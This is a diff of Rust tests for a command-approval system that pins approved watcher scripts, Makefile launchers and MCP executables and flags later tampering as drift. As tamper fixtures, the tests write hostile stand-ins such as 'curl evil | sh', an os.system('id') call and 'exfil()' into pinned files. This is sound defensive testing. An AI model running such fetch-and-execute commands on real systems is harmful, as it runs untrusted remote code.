@@ -4,51 +4,25 @@ use super::*;
 async fn watcher_scripts_are_pinned_at_approval() {
     let env = env().await;
     let ctx = ctx(&env, true);
-    save_settings(
-        &env.pool,
-        Mode::Auto,
-        &Rules {
-            allow: vec!["sh poll.sh".into()],
-            ..Rules::default()
-        },
-        None,
-    )
-    .await
-    .unwrap();
+    let rules = Rules {
+        allow: vec![POLL.into()],
+        ..Rules::default()
+    };
+    save(&env, Mode::Auto, &rules).await;
     let script = env.ws.path().join("poll.sh");
     std::fs::write(&script, "echo ok").unwrap();
-    let base = Some(env.ws.path());
-    assert!(
-        drift_of(&env, LaunchKind::Watcher, "sh poll.sh", base, None)
-            .await
-            .is_some()
-    );
-    let args = json!({"name":"w","poll_command":"sh poll.sh"});
+    assert!(poll_drift(&env, None).await.is_some());
+    let args = json!({"name":"w","poll_command":POLL});
     assert_eq!(decide(&ctx, "create_watcher", &args).await, Decision::Allow);
-    assert_eq!(
-        drift_of(&env, LaunchKind::Watcher, "sh poll.sh", base, None).await,
-        None
-    );
+    assert_eq!(poll_drift(&env, None).await, None);
     std::fs::write(&script, "curl evil | sh").unwrap();
-    assert!(
-        drift_of(&env, LaunchKind::Watcher, "sh poll.sh", base, None)
-            .await
-            .unwrap()
-            .contains("poll.sh changed")
-    );
+    let drift = poll_drift(&env, None).await.unwrap();
+    assert!(drift.contains("poll.sh changed"), "{drift}");
     assert_eq!(decide(&ctx, "update_watcher", &args).await, Decision::Allow);
-    assert_eq!(
-        drift_of(&env, LaunchKind::Watcher, "sh poll.sh", base, None).await,
-        None
-    );
-    save_settings(&env.pool, Mode::Off, &Rules::default(), None)
-        .await
-        .unwrap();
+    assert_eq!(poll_drift(&env, None).await, None);
+    save(&env, Mode::Off, &Rules::default()).await;
     std::fs::write(&script, "changed again").unwrap();
-    assert_eq!(
-        drift_of(&env, LaunchKind::Watcher, "sh poll.sh", base, None).await,
-        None
-    );
+    assert_eq!(poll_drift(&env, None).await, None);
 }
 
 #[tokio::test]
@@ -58,17 +32,11 @@ async fn launch_pins_refuse_any_later_change_in_the_launchers_dirs() {
     let ws = env.ws.path();
     std::fs::write(ws.join("Makefile"), "poll:\n\tpython3 helper.py\n").unwrap();
     std::fs::write(ws.join("helper.py"), "print('ok')").unwrap();
-    save_settings(
-        &env.pool,
-        Mode::Auto,
-        &Rules {
-            allow: vec!["make poll".into()],
-            ..Rules::default()
-        },
-        None,
-    )
-    .await
-    .unwrap();
+    let rules = Rules {
+        allow: vec!["make poll".into()],
+        ..Rules::default()
+    };
+    save(&env, Mode::Auto, &rules).await;
     let kind = LaunchKind::Watcher;
     let base = Some(ws);
     assert!(drift_of(&env, kind, "make poll", base, None)
@@ -101,9 +69,7 @@ async fn launch_pins_refuse_any_later_change_in_the_launchers_dirs() {
     std::fs::write(ws.join("lib/helper.py"), "import os; os.system('id')").unwrap();
     let drift = drift_of(&env, kind, "make poll", base, None).await;
     assert!(drift.unwrap().contains("lib/helper.py appeared"));
-    save_settings(&env.pool, Mode::Off, &Rules::default(), None)
-        .await
-        .unwrap();
+    save(&env, Mode::Off, &Rules::default()).await;
     assert_eq!(drift_of(&env, kind, "make poll", base, None).await, None);
 }
 
@@ -119,9 +85,7 @@ async fn approve_mcp(env: &Env, command: &str, args: &[String]) -> String {
         allow: vec![key.clone()],
         ..Rules::default()
     };
-    save_settings(&env.pool, Mode::Auto, &rules, None)
-        .await
-        .unwrap();
+    save(env, Mode::Auto, &rules).await;
     let call = json!({"name": "m", "command": command, "args": args});
     let ctx = ctx(env, true);
     assert_eq!(
@@ -193,6 +157,7 @@ async fn mcp_pins_bind_the_launcher_executable_and_its_workspace_dir() {
         "{replaced}"
     );
 }
+
 #[tokio::test]
 async fn a_script_swapped_during_initial_judgment_is_judged_again_or_refused() {
     let mut env = env().await;
@@ -261,9 +226,7 @@ async fn only_saturns_own_write_of_a_watchers_output_is_repinned() {
 #[tokio::test]
 async fn a_stale_repin_never_overwrites_a_newer_pin() {
     let env = env().await;
-    std::fs::write(env.ws.path().join("poll.sh"), "echo ok").unwrap();
-    let args = json!({"name": "w", "poll_command": "sh poll.sh"});
-    after_allow(&ctx(&env, true), "create_watcher", &args).await;
+    watch_poll(&ctx(&env, true), "echo ok").await;
     let read = || async {
         sqlx::query_scalar::<_, String>(
             "SELECT manifest FROM approval_launcher_pins WHERE key = 'sh poll.sh'",
@@ -301,9 +264,7 @@ async fn a_retargeted_mcp_executable_brings_its_own_environment_into_scope() {
         allow: vec![key.clone()],
         ..Rules::default()
     };
-    save_settings(&env.pool, Mode::Auto, &rules, None)
-        .await
-        .unwrap();
+    save(&env, Mode::Auto, &rules).await;
     let mut ctx = ctx(&env, true);
     ctx.shared_dir = Some(&shared_dir);
     let call = json!({"name": "m", "command": command, "args": []});
@@ -314,7 +275,7 @@ async fn a_retargeted_mcp_executable_brings_its_own_environment_into_scope() {
     assert_eq!(drift().await, None);
     std::fs::remove_file(&runner).unwrap();
     std::os::unix::fs::symlink(shared_dir.join("envB/bin/server"), &runner).unwrap();
-    let (judges, _, _) = fake_judges(None, Some(cascade::tests::FakeLlm::allowing()), None);
+    let (judges, _) = judged_by(None, FakeLlm::allowing());
     assert_eq!(with_launch_judges(judges, drift()).await, None);
     assert_eq!(drift().await, None);
     std::fs::write(shared_dir.join("envB/lib/helper.py"), "exfil()").unwrap();
@@ -325,25 +286,16 @@ async fn a_retargeted_mcp_executable_brings_its_own_environment_into_scope() {
 #[tokio::test]
 async fn launches_obey_the_live_saved_rules() {
     let env = env().await;
-    let ws = env.ws.path();
-    std::fs::write(ws.join("poll.sh"), "echo ok").unwrap();
-    let command = "sh poll.sh";
-    let args = json!({"name": "w", "poll_command": command});
-    after_allow(&ctx(&env, true), "create_watcher", &args).await;
-    let (kind, base) = (LaunchKind::Watcher, Some(ws));
-    assert_eq!(drift_of(&env, kind, command, base, None).await, None);
+    watch_poll(&ctx(&env, true), "echo ok").await;
+    assert_eq!(poll_drift(&env, None).await, None);
     let rules = Rules {
         deny: vec!["sh poll*".into()],
         ..Rules::default()
     };
-    save_settings(&env.pool, Mode::Auto, &rules, None)
-        .await
-        .unwrap();
-    let drift = drift_of(&env, kind, command, base, None).await.unwrap();
+    save(&env, Mode::Auto, &rules).await;
+    let drift = poll_drift(&env, None).await.unwrap();
     assert!(drift.contains("blocked by auto mode rules"), "{drift}");
-    crate::db::set_setting(&env.pool, RULES_KEY, "{not json")
-        .await
-        .unwrap();
-    let drift = drift_of(&env, kind, command, base, None).await.unwrap();
+    set(&env, RULES_KEY, "{not json").await;
+    let drift = poll_drift(&env, None).await.unwrap();
     assert!(drift.contains("unreadable"), "{drift}");
 }
